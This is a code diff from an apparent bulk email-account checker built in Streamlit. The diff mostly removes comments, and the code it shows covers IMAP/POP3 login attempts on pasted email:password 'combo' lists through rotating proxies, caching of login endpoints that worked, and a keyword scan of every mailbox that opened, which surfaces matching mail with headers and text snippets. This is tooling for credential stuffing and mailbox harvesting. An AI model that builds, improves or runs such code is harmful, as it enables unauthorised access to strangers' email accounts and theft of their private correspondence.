-_KW_SCAN_READ_TO = 30.0      # read allowance armed on the LIVE socket
-_KW_OPEN_BUDGET = 75.0       # rebind of the 60s wall
-_KW_PLAIN_FLOOR = 10.0       # rebind - the plaintext tail keeps a real turn
-_KW_RETRY_FLOOR = 16.0       # rebind - the one best-rung retry gets the same
-KW_POP_BUDGET = 35.0         # rebind of the 28s POP3 wall
-
+_KW_SCAN_READ_TO = 30.0
+_KW_OPEN_BUDGET = 75.0
+_KW_PLAIN_FLOOR = 10.0
+_KW_RETRY_FLOOR = 16.0
+KW_POP_BUDGET = 35.0
 
 def _kw_arm_read(mail, seconds):
-    """Put a read allowance on a LIVE session. Best effort, never raises.
-
-    v13.86 FIX KW-SCAN-READ-1: the scan that follows the login reads mail
-    through this same socket, so the connect allowance cannot be left on it.
-    A wrapper without a settable socket is left as it was rather than turned
-    into a failed dial here.
-    """
     try:
         to = float(seconds)
     except Exception:
@@ -27534,24 +26577,19 @@ def _kw_arm_read(mail, seconds):
     except Exception:
         pass
 
-
 def _kw_imap_try_armed(host, port, mode, px, email, password, ins, to=None):
-    """_kw_imap_try, with the read re-armed once the login has landed."""
     mail, err, obj = _kw_imap_try_base(host, port, mode, px, email, password,
                                        ins, to=to)
     if mail is not None:
         _kw_arm_read(mail, _KW_SCAN_READ_TO)
     return mail, err, obj
 
-
 def _kw_pop_try_armed(host, port, mode, px, email, password, ins, to=None):
-    """The POP3 twin of _kw_imap_try_armed."""
     mail, err, obj = _kw_pop_try_base(host, port, mode, px, email, password,
                                       ins, to=to)
     if mail is not None:
         _kw_arm_read(mail, _KW_SCAN_READ_TO)
     return mail, err, obj
-
 
 _kw_imap_try_base = _kw_imap_try
 _kw_pop_try_base = _kw_pop_try
@@ -27560,9 +26598,6 @@ _kw_pop_try = _kw_pop_try_armed
 # @@ENDSUB 087.7
 
 # @@SUB 087.8 KW_ONLY_HANDOVER
-# v13.86 FIX KW-RACE-3 / KW-RACE-4 / KW-RACE-5:
-# Submit staged picks only after all six names exist. Clear armed+pending in the
-# same step so a later rerun cannot restage/resubmit the same four accounts.
 _KW_HAND_SIX = ("get_servers", "host_conf", "_kw_imap_open_proven",
                 "_kw_pop_open_proven", "_kw_proven_get", "_kw_endpoint_get")
 _kw_hand_need = [_n for _n in _KW_HAND_SIX if _n not in globals()]
@@ -27602,8 +26637,6 @@ if _kw_pending_pick and not _kw_hand_need:
         kw_drain(0.0)
     except Exception:
         pass
-    # Do not st.rerun() here: a full rerun was able to restage on some presses.
-    # The valid-only pump below already drains and reruns while pending > 0.
 elif kw_pending() > 0:
     try:
         _kw_hand_t0 = float(str_lit.session_state.get("_kw_only_t0") or 0.0)
@@ -27621,43 +26654,6 @@ elif kw_pending() > 0:
 # @@ENDSUB 087.8
 
 def _kw_rescan_unscanned():
-    """Re-queue every unscanned account for the SCAN only. Script thread.
-
-    v13.86 FIX KW-UNSCANNED-2: the list is only useful if it can be retried. Each
-    account goes back through kw_scan_resubmit(), which does not touch its verdict
-    and does not clear the other queued results. The list is left alone - an
-    account drops off when _kw_note_outcome() sees it finally open, so a retry
-    that fails again simply stays on it.
-
-    v13.86 FIX KW-DIRECT-1: and a retry now has somewhere to go - the scan falls
-    back to DIRECT, so re-running these is not the same proxy wall again. The
-    message says so, and says the scans are running.
-
-    v13.86 FIX KW-DIRECT-2: DIRECT is no longer the fallback, it is the first
-    rung - _kw_scan_pure() puts it at index 0 and the sampled proxy behind it, so
-    the retry opens direct before it costs a dead node's timeout.
-
-    v13.86 FIX KW-RESCAN-2: AND THE RETRY IS DRIVEN. This callback used to submit
-    and set a flash and then return - after a run nothing reruns and nothing calls
-    kw_drain(), so the finished scans were never applied and never drawn, and the
-    page sat on the flash message for ever. That is the whole of "it does
-    nothing". A deadline is left in the session now and block 105's poll loop
-    drains and repaints on a half-second cadence until the queue empties.
-
-    v13.86 FIX KW-RESCAN-3: AND THE LIST SHRINKS AS THEY GO. The account is dropped
-    from kw_unscanned for each submit that SUCCEEDED, so the strip visibly empties
-    instead of holding the same count; _kw_note_outcome() puts a combo straight
-    back if the retry fails again, so nothing is ever lost. The flash reports what
-    was queued, not what was asked for.
-
-    v13.86 FIX KW-PLAIN-1: and the retry is no longer the same wall - the opener
-    now tries the endpoint the verdict used and a plaintext rung, which is what
-    makes a second attempt able to produce a different answer at all.
-
-    v13.86 FIX KW-OPEN-4: AND THE DOMAIN MEMORY IS WHY A SECOND ACCOUNT ON THE
-    SAME DOMAIN IS NOT A RETRY AT ALL - the endpoint a sibling already logged in
-    on is tried before the ladder, so these accounts usually open first try.
-    """
     try:
         pending = list(str_lit.session_state.get("kw_unscanned") or [])
     except Exception:
@@ -27699,20 +26695,7 @@ def _kw_rescan_unscanned():
             "warning", "Nothing could be queued - the scan pool refused them. Try "
             "again in a moment.")
 
-
 def _kw_filter_options(rows):
-    """The accounts and keywords the selectors may offer. Never raises.
-
-    v13.86 FIX KW-FILTER-4: BOTH LISTS COME FROM THE HITS, NOT FROM THE QUEUE.
-    KW-FILTER-3 offered clean_lines, so a 132-line paste produced "132 offered"
-    before the engine had read a mailbox - 129 of them could only ever produce an
-    empty panel. The selectors are for reading hits, so they offer exactly what
-    can be read:
-      accounts  every account that produced a hit row
-      keywords  every keyword the count table and the rows carry
-    De-duplicated, sorted, bounded. A run that produced no hits offers nothing,
-    and the block is not drawn at all in that case.
-    """
     _a, _k = [], []
     for _r in rows:
         _em = str(_r.get("email") or "").strip()
@@ -27727,16 +26710,7 @@ def _kw_filter_options(rows):
     return (sorted(dict.fromkeys(_x for _x in _a if _x))[:KW_FILTER_ACCT_CAP],
             sorted(dict.fromkeys(_x for _x in _k if _x))[:KW_FILTER_KW_CAP])
 
-
 def _kw_acct_labels(rows):
-    """Per-account label: "address - country - words that hit - occurrences".
-
-    v13.86 FIX KW-ACCT-1: a bare address says nothing about what is behind it.
-    The country comes from the sorter's own resolution, so a manual override wins
-    and an unresolved domain reads Global; the words are the distinct keywords on
-    that account's rows; the figure is their total. Built once per run, when the
-    filter block paints, never on a repaint.
-    """
     _cmap = {}
     try:
         _cmap = dict(str_lit.session_state.get("cs_map") or {})
@@ -27770,20 +26744,7 @@ def _kw_acct_labels(rows):
                      + " - " + str(_slot["n"]))
     return _out
 
-
 def _kw_filter_prune(key, options):
-    """Drop selections that no longer exist, BEFORE the widget is constructed.
-
-    Streamlit validates a keyed multiselect's session value against its options
-    and raises "Every Multiselect default value must exist in options" when one
-    is gone - which a clear, or a run whose rows moved on, does to every previous
-    pick. Assigning here is legal because the widget for this key does not exist
-    yet in this run, and an empty list is meaningful: it means "show all".
-
-    v13.86 FIX KW-FILTER-6: AND THE PRUNED RESULT IS SAVED. The mirror would
-    otherwise keep handing back names the rows no longer carry, and every reload
-    would prune them again for nothing.
-    """
     if key not in str_lit.session_state:
         str_lit.session_state[key] = []
         return
@@ -27797,26 +26758,7 @@ def _kw_filter_prune(key, options):
         except Exception:
             pass
 
-
 def render_kw_panel():
-    """The live hit panel. Cheap, module level, repainted by block 106.
-
-    v13.86 FIX KW-FILTER-3: the filter widgets live in _kw_filter_slot and are
-    constructed ONCE per script run, ABOVE the empty guard - see the long note at
-    the head of this block for why each of the three old faults existed.
-
-    v13.86 FIX KW-FILTER-4: and they are only constructed once there is a row to
-    filter, so nothing is offered that cannot be read.
-
-    v13.86 FIX KW-EMPTY-1: and an empty-mailbox figure counts as content - both
-    guards carry it, so a run whose only outcome was empty mailboxes paints the
-    card row instead of the "no keyword scan yet" caption.
-
-    v13.86 FIX KW-EMPTY-3: and the FOURTH CARD IS THE MERGED ONE. The clean and
-    empty cards said the same thing twice; they are one card now, labelled
-    "Account scanned no hit found in the mailbox", carrying kw_cleared_n - which
-    already counts both, so nothing is added or subtracted to draw it.
-    """
     if not str_lit.session_state.get("bb_kw_panel_show"):
         return
     live = globals().get("_kw_live")
@@ -27860,9 +26802,6 @@ def render_kw_panel():
     except Exception:
         pend_n = 0
 
-    # ---- the selectors. Painted once per run, into their own slot, and only
-    # ---- once there is a hit row to filter - so they never offer an account
-    # ---- the scan has not touched, and no markdown below can replace them.
     _acct_opts, _kw_opts = _kw_filter_options(rows)
     _kw_filter_prune("kw_filter_accounts", _acct_opts)
     _kw_filter_prune("kw_filter_keywords", _kw_opts)
@@ -27875,7 +26814,6 @@ def render_kw_panel():
                                  or []) if a in set(_acct_opts)]
         _picked_k = [k for k in (str_lit.session_state.get("kw_filter_keywords")
                                  or []) if k in set(_kw_opts)]
-        # KW-ACCT-1: the per-account labels, built once here.
         try:
             _acct_labels = _kw_acct_labels(rows)
         except Exception:
@@ -27941,12 +26879,6 @@ def render_kw_panel():
         except Exception:
             pass
 
-    # v13.86 FIX KW-EMPTY-2: ONE PREDICATE FOR BOTH GUARDS. The guard here and the
-    # paint gate below used to be two different truthiness tests, and neither of
-    # them looked at kw_cleared_n or kw_skipped_n - so a run that was scanning
-    # perfectly and coming back clean painted the "no hit row yet" line with no
-    # cards and no figures at all. Whatever makes this guard pass now also makes
-    # the cards draw.
     try:
         _clear_n_g = int(str_lit.session_state.get("kw_cleared_n") or 0)
     except Exception:
@@ -27965,7 +26897,6 @@ def render_kw_panel():
             "opened is listed separately as unscanned, never as a zero.")
         return
 
-    # Read only - the widget keys are assigned above, before the widgets exist.
     _sel_a = [a for a in (str_lit.session_state.get("kw_filter_accounts") or [])
               if (not _acct_opts) or a in _acct_opts]
     _sel_k = [k for k in (str_lit.session_state.get("kw_filter_keywords") or [])
@@ -27998,13 +26929,9 @@ def render_kw_panel():
     _occ = (sum(int(v or 0) for v in _fcounts.values())
             or sum(int(r.get("total") or 0) for r in _frows))
 
-    # KW-ACCT-2: distinct mailboxes behind the rows, not messages and not hits.
     _acct_hit_n = len({str(_r.get("email") or "").strip()
                        for _r in _frows if str(_r.get("email") or "").strip()})
 
-    # v13.86 FIX KW-EMPTY-2: the clean, empty and skipped figures, and the number
-    # of mailboxes actually read. The read figure is what proves the scan is
-    # alive on a run that has found nothing yet.
     try:
         _clear_n = int(str_lit.session_state.get("kw_cleared_n") or 0)
     except Exception:
@@ -28029,7 +26956,6 @@ def render_kw_panel():
     except Exception:
         _trace_on = True
 
-    # REPLACE one HTML block - do not open `with row_target` and append.
     if _has_any:
         _html = (
             "<div style='display:flex;gap:10px;margin:6px 0 10px 0;flex-wrap:wrap'>"
@@ -28051,9 +26977,6 @@ def render_kw_panel():
             + str(_acct_hit_n) + "</div>"
             "<div style='font-size:12px;opacity:.75;margin-top:4px'>Accounts hit</div>"
             "</div>"
-            # KW-EMPTY-3: the merged card. kw_cleared_n already counts the empty
-            # mailboxes, so this is one figure and not a sum of two. The label is
-            # long on purpose and wraps inside its own column.
             "<div style='flex:1;min-width:104px;background:rgba(148,163,184,.10);"
             "border:1px solid rgba(148,163,184,.35);border-radius:12px;padding:12px 14px'>"
             "<div style='font-size:26px;font-weight:800;line-height:1'>"
@@ -28062,10 +26985,6 @@ def render_kw_panel():
             "Account scanned no hit found in the mailbox</div>"
             "</div></div>"
         )
-        # v13.86 FIX KW-EMPTY-2: NO ROWS IS NOT "NOTHING HAPPENED". This used to
-        # be a bare "no hit row yet" line, which is what a healthy clean run looks
-        # like - so the panel read as broken while it was working. The number of
-        # mailboxes read is printed instead, with the state the run is in.
         if not rows:
             _tail_note = ""
             if _trace_on:
@@ -28125,38 +27044,18 @@ def render_kw_panel():
     else:
         trace_target.caption("No scan trace yet.")
 
-
-# v13.86 FIX KW-SCAN-TAIL-1: COLLECT WHAT THE RUN COULD NOT WAIT FOR. The scan
-# pool is a handful of workers against scans that take 13-30s, so a run of any
-# size ends with the queue still full; block 106 drains during the run and for a
-# bounded tail, and this is the only cadence left afterwards. kw_drain() applies
-# every finished result and repaints itself, so the explicit call below just
-# paints the (now current) state. Skipped while a run is live, where block 106
-# owns the drain. Guarded, because a session that never scanned has nothing to
-# drain.
 if not STATE.get("run_active"):
     try:
         kw_drain()
     except Exception:
         pass
 
-# The first paint. Block 087 could not make this call - the function did not
-# exist yet when it ran - so it is made here, immediately after the def, which is
-# the earliest legal point. It paints into _kw_live, because the tabs below do not
-# exist yet either. Block 106 repaints as hits land.
 render_kw_panel()
 
 _kw_rescan_flash = str_lit.session_state.pop("_kw_rescan_flash", None)
 if _kw_rescan_flash:
     getattr(str_lit, _kw_rescan_flash[0], str_lit.info)(_kw_rescan_flash[1])
 
-# v13.86 FIX KW-RESCAN-2: DRIVE THE RE-SCAN. The callback only queues; without a
-# cadence of its own the finished scans are applied by nobody and the page never
-# repaints, which is exactly "Re-queued 14 ... and nothing happens". This loop
-# drains and repaints on the script thread every half second - the same mechanism
-# block 106 uses during a run - until the queue empties or the deadline passes.
-# Never while a run is live: block 106 owns the drain then. Guarded throughout, so
-# a session that never pressed Re-scan skips it in one test.
 if not STATE.get("run_active"):
     try:
         _rescan_until = float(str_lit.session_state.get("_kw_rescan_until") or 0.0)
@@ -28220,7 +27119,6 @@ status_text = _NullUI()
 
 
 def _bucket_combo_html(line, col):
-    """One bucket line -> the combo in bold, wrapping. Verdict tail dropped."""
     combo, _sep, detail = str(line).partition(" | ")
     combo = combo.strip() or str(line).strip()
     return ("<div style='font-family:ui-monospace,monospace;font-size:12px;"
@@ -28233,12 +27131,6 @@ _autostart = str_lit.session_state.pop("_batch_autostart", None)
 if _autostart:
     start_engine_btn = True
 
-# v13.86 FIX KW-STOP-1: THE REASON IS STAMPED FROM THE RECORD, NOT THE LIVE FLAG.
-# A click on Stop cannot be served while the script sits inside block 106's loop -
-# Streamlit queues the rerun until the loop returns, and by then the finally has
-# already cleared run_active, so `stop_engine_btn and STATE.get("run_active")` was
-# never true and the reason was never recorded. The record is the honest signal:
-# while it still says "running", the click was a stop.
 if stop_engine_btn:
     _stop_rec = {}
     try:
@@ -28249,25 +27141,6 @@ if stop_engine_btn:
         runstate.note("Stopped by user (Stop button)")
         str_lit.rerun()
 
-# v13.86 FIX KW-13: A RELOAD REBUILDS THE TABS. A refresh never sets
-# start_engine_btn, and block 106 is the body of the try INSIDE the branch below,
-# so on a reload neither the tabs nor their slots were ever created and the Live
-# Trace tab and the report tab simply vanished. This arm is `if not
-# start_engine_btn:` and it sits immediately BEFORE the branch, which makes it
-# mutually exclusive with a press without needing to know where the branch closes
-# - and it does not close until well past block 106. It rebuilds the two missing
-# tabs from what the first paint already restored and starts nothing: no pool
-# work, no executor, no verdict.
-#
-# The guard is the restored panel itself, so a genuinely empty session still gets
-# nothing. The copy under the controls is blanked once the tab exists, because
-# the tab is the target from then on - one copy on the page, never two. That
-# includes _kw_trace_slot (KW-SLOT-1): 087 paints it at load, so without the
-# empty here the log appears twice and the under-controls copy stays frozen.
-#
-# KW-FILTER-3: _kw_filter_slot is NOT emptied here. The selectors belong under
-# the controls, where the keyword settings they filter are, and they must survive
-# the handover or the tab would take them away.
 if not start_engine_btn and (str_lit.session_state.get("kw_hits_results")
                              or str_lit.session_state.get("kw_trace")
                              or str_lit.session_state.get("kw_hits_detail")):
@@ -28352,31 +27225,6 @@ if start_engine_btn:
             pass
     clear_proxy_quarantine()
     log_probe_event("run start: 407 quarantine cleared")
-    # The keyword counters are per RUN, so they reset with the run - a stale
-    # total from the last run would read as progress this one never made. The
-    # detail list resets with them, or the panel would open on the last run's
-    # hits and the first new one would look like a duplicate.
-    # v13.86 FIX KW-UNSCANNED-1: the unscanned queue and the two new counters go
-    # with them, so a new run never opens onto the last run's unscanned accounts.
-    # v13.86 FIX KW-SKIP-1: the skipped figure resets with them, for the same
-    # reason - it belongs to one run.
-    # v13.86 FIX KW-COUNT-1: and the settled marker clears with them, so the new
-    # run shows "still scanning" again while its own queue is live.
-    # v13.86 FIX KW-PROVEN-1: and the proven endpoints go too - they describe THIS
-    # run's verdicts, and a stale host from the last run would be tried first on
-    # every account of this one. The DOMAIN cache is NOT reset (KW-OPEN-4): it is
-    # this user's own memory of endpoints that genuinely answered, and throwing it
-    # away at the start of every run would put the ladder back on every account.
-    # v13.86 FIX KW-FILTER-5: THE TWO FILTER KEYS ARE NOT ASSIGNED HERE ANY MORE.
-    # They are widget-bound, the module-level first paint has already built those
-    # widgets, and Streamlit 1.66 raises StreamlitWidgetAlreadyInstantiatedError
-    # for a later assignment. The prune in render_kw_panel() already drops every
-    # pick the new row set does not offer, so the reset was redundant anyway. The
-    # two repaint stamps are plain keys, not widget keys, so they stay.
-    # v13.86 FIX KW-CLEAR-GUARD-1: and both clear-arm stamps go too, so a button
-    # armed before the run cannot fire on the first press of the next one.
-    # v13.86 FIX KW-EMPTY-1: and the empty-mailbox figure resets with the rest -
-    # it belongs to one run, exactly like the clean and skipped figures beside it.
     str_lit.session_state["kw_counts"] = {}
     str_lit.session_state["kw_trace"] = []
     str_lit.session_state["kw_hits_detail"] = []
@@ -28390,21 +27238,8 @@ if start_engine_btn:
     str_lit.session_state["_kw_export_ts"] = 0.0
     str_lit.session_state["_kw_arm_hits"] = 0.0
     str_lit.session_state["_kw_arm_trace"] = 0.0
-    # @@SUB 106.1 KW_RUN_RESET_LEFT
     str_lit.session_state["kw_scan_settled"] = False
     str_lit.session_state["kw_scan_left"] = 0
-    # v13.86 FIX KW-PROVEN-KEEP-1: kw_proven is NOT cleared here. The valid-only
-    # keyword scan and Re-scan need the Host:Port the last VALID verdict won on,
-    # and clearing it at every checker start forced every no-recheck open onto a
-    # cold ISP ladder and marked the pick UNSCANNED.
-    # v13.86 FIX KW-PROVEN-KEEP-2: the clear had been re-added under this exact
-    # comment, so the note described the code that was not there. The map now
-    # survives a run as the comment always claimed. Staleness cannot run away:
-    # _kw_note_proven() overwrites an account's entry on its next VALID verdict
-    # and enforces _KW_PROVEN_MAX, and a wrong entry is only ever dialled first,
-    # never trusted - the ladder falls straight through it. Hit/trace counters
-    # above still reset per run.
-    # @@ENDSUB 106.1
     try:
         str_lit.session_state.pop("_kw_rescan_until", None)
     except Exception:
@@ -28463,8 +27298,6 @@ if start_engine_btn:
         category_queue_map[engine_action_mode] = [
             _raw_of(x) for x in str_lit.session_state.get(_label_to_key[engine_action_mode], [])
         ]
-    # FIX CS-2: the sent sorter section, combos only - _cs_selection_combos()
-    # already cuts each line at "|" and drops the group headers.
     _cs_run_lbl = _cs_label()
     if _cs_run_lbl:
         category_queue_map[_cs_run_lbl] = _cs_selection_combos()
@@ -28496,10 +27329,6 @@ if start_engine_btn:
         _targets_changed = bool(_tg) and list(_tg) != _prev_tg
         with alive_pool_lock:
             _pool_warm = bool(alive_pool)
-        # v13.86 FIX KW-START-1: 20s + a 45s synchronous probe was up to 65s of
-        # dead time before the first account was dispatched. 5s + 20s now, and the
-        # run starts on whatever the pool holds either way - an account that finds
-        # no node falls through to DIRECT on its own, which beats standing still.
         if not _pool_warm:
             with str_lit.spinner("Cold pool - brief wait for the probe, then starting..."):
                 _t0 = time.time()
@@ -28638,17 +27467,6 @@ if start_engine_btn:
                     bucket_placeholders[_key] = str_lit.empty()
             report_log_container = str_lit.empty()
         with exec_tab3:
-            # The elements the panel paints into. Kept in the module dict, not in
-            # session_state - a container belongs to ONE script run.
-            #
-            # v13.86 FIX KW-PANEL-8: TWO ELEMENTS, NOT THREE. This tab used to make
-            # a head, a hits AND a trace slot and the renderer painted the whole hit
-            # block into all three, so the summary line and every row appeared three
-            # times down the tab. One head (the hits) and one trace is the whole set
-            # now, and render_kw_panel() fills exactly one of them per group.
-            #
-            # v13.86 FIX KW-PANEL-10: and a third for the Re-scan button, which used
-            # to live in this block and therefore only appeared after a reload.
             str_lit.caption(
                 "Every keyword hit as it lands: the account, the folder, the email "
                 "date, how many times the keyword hit, the headers and a window of "
@@ -28659,21 +27477,12 @@ if start_engine_btn:
             _kw_panel["head"] = str_lit.empty()
             _kw_panel["trace"] = str_lit.empty()
             _kw_panel["rescan"] = str_lit.empty()
-            # v13.86 FIX KW-PANEL-9: the copy under the controls is blanked now the tab
-            # exists - the module-level first paint already drew the whole panel there,
-            # so without this the panel would sit on the page twice during a run.
-            # KW-SLOT-1: _kw_trace_slot goes with it, or the log appears under the
-            # controls AND in the tab and the under-controls copy is the frozen one.
-            # KW-FILTER-3: the filter slot stays - the selectors are used from the
-            # controls, not from the tab.
             try:
                 _kw_live.empty()
                 _kw_live_rescan.empty()
                 _kw_trace_slot.empty()
             except Exception:
                 pass
-            # First paint inside the tab, so it is populated before the first account
-            # is dispatched rather than after it.
             render_kw_panel()
         _full_queue = (accounts_to_check[:CFG["MAX_ACCOUNTS"]]
                        if CFG["MAX_ACCOUNTS"] > 0 else list(accounts_to_check))
